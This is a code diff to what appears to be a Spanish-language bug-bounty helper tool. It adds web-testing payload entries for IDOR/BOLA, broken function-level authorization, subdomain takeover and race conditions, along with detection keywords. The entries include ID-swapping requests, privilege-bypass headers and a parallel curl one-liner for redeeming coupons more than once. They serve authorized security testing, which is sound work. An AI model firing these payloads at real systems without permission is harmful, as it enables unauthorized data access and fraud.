@@ -25,6 +25,10 @@ CATEGORY_LABELS = {
     "auth_reset": "Reset de contraseña / Host header",
     "business_logic": "Lógica de negocio",
     "insecure_deserialization": "Deserialización insegura",
+    "idor": "IDOR / BOLA",
+    "bfla": "BFLA (autorización por función)",
+    "takeover": "Subdomain Takeover",
+    "race": "Race Condition",
 }
 
 PAYLOADS: list[dict] = [
@@ -225,6 +229,50 @@ PAYLOADS: list[dict] = [
      "payload": "Cookies/parámetros en base64 (`rO0AB` Java, `O:8:` PHP, pickle Python) o cabeceras tipo X-Data",
      "where": "Cookies, tokens, parámetros ocultos",
      "note": "Modifica un valor del objeto serializado y observa errores de deserialización. Para explotar usa ysoserial/phpggc solo en entorno autorizado."},
+
+    # ---------------- IDOR / BOLA ----------------
+    {"category": "idor", "title": "ID±1 y sustitución entre cuentas",
+     "payload": "<ID_DE_A> → <ID_DE_B>   |   <ID_DE_A>+1   |   <ID_DE_A>-1   |   0 / -1",
+     "where": "Parámetros de ruta o query que identifican objetos (users/42, orders?id=...)",
+     "note": "Con el token de la Cuenta A pide el objeto de la Cuenta B. 200 con datos de B = IDOR."},
+    {"category": "idor", "title": "IDs en otros formatos",
+     "payload": "UUID de A/B   |   array de IDs [1,2,3]   |   objeto anidado {\"id\":[B]}",
+     "where": "APIs REST/GraphQL con identificadores no numéricos",
+     "note": "Prueba filtros/expand que acepten listas de IDs: pueden devolver objetos no autorizados."},
+    {"category": "idor", "title": "Métodos de escritura (impacto)",
+     "payload": "PUT /objeto/<ID_DE_B>   |   PATCH   |   DELETE",
+     "where": "Mismo endpoint donde confirmaste lectura cruzada",
+     "note": "Solo cambios inocuos en tu cuenta B de prueba. Escritura cruzada eleva la severidad."},
+
+    # ---------------- BFLA ----------------
+    {"category": "bfla", "title": "Rol normal en endpoint privilegiado",
+     "payload": "Token de usuario normal → /api/admin/users | /api/internal/...",
+     "where": "Endpoints de administración descubiertos en JS/docs",
+     "note": "Si un usuario sin privilegios recibe 200 y ejecuta la acción, hay BFLA."},
+    {"category": "bfla", "title": "Override de método / cabeceras de rol",
+     "payload": "X-HTTP-Method-Override: DELETE  |  X-Original-URL: /admin  |  X-Forwarded-For: 127.0.0.1",
+     "where": "Endpoints con autorización solo en la UI o por IP interna",
+     "note": "Prueba con tu usuario normal y confirma si la respuesta es 200."},
+
+    # ---------------- Subdomain takeover ----------------
+    {"category": "takeover", "title": "CNAME colgante",
+     "payload": "dig CNAME <sub.dominio> +short   →   apunta a GitHub Pages/Heroku/S3/Azure pero el recurso no existe",
+     "where": "Subdominios in-scope con CNAME a servicios externos",
+     "note": "Reclama el recurso con una página PoC inocua identificada; no uses contenido malicioso."},
+    {"category": "takeover", "title": "Respuestas típicas de recurso libre",
+     "payload": "NoSuchBucket · There isn't a GitHub Pages site here · no such app · No such project",
+     "where": "Respuesta HTTP del subdominio",
+     "note": "Ese mensaje confirma que el recurso externo está disponible para reclamar."},
+
+    # ---------------- Race condition ----------------
+    {"category": "race", "title": "Disparar peticiones en paralelo",
+     "payload": "seq 1 20 | xargs -P 20 -I_ curl -s -o /dev/null -w '%{http_code}\\n' -X POST '<URL>' -H 'Authorization: Bearer <TOKEN>' -d 'code=<CUPON_UNICO>'",
+     "where": "Canje de cupón/saldo, votos, invitaciones, retiradas (acción de un solo uso)",
+     "note": "Si la acción se aplica más veces de las permitidas, hay race condition con impacto."},
+    {"category": "race", "title": "Single-packet attack (Burp Pro)",
+     "payload": "En Repeater: seleccionar peticiones → «Send group in parallel (single-packet attack)»",
+     "where": "Burp Suite Pro",
+     "note": "Lanza varias peticiones en el mismo instante para reducir la ventana de carrera."},
 ]
 
 
@@ -261,6 +309,10 @@ def detect_categories(text: str) -> list[str]:
         "auth_reset": ("reset", "forgot password", "host header"),
         "business_logic": ("business logic", "lógica", "workflow"),
         "insecure_deserialization": ("deserializ", "pickle", "serializ"),
+        "idor": ("idor", "bola", "broken object", "insecure direct object"),
+        "bfla": ("bfla", "broken function", "escalada de privilegios", "privilege escalation"),
+        "takeover": ("takeover", "cname colgante", "subdomain takeover", "dangling"),
+        "race": ("race condition", "condición de carrera", "condicion de carrera"),
     }
     found = []
     for cat, kws in mapping.items():
